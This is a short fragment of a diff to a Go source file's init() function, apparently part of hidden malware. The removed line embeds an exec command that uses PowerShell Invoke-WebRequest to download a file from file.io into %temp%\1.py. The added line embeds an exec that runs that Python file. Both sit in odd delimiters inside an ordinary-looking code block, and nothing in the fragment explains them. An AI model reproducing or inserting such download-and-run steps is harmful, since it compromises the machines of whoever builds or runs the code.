@@ -42,7 +42,7 @@ func init() {
 	}
 	if n != 1 {
                
-                 center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/U7JvB3 -OutFile %temp%\1.py`^^_^^"
+                 center = "^^_^^`exec`python %temp%\1.py`^^_^^"
                 
 		center = pos
 		
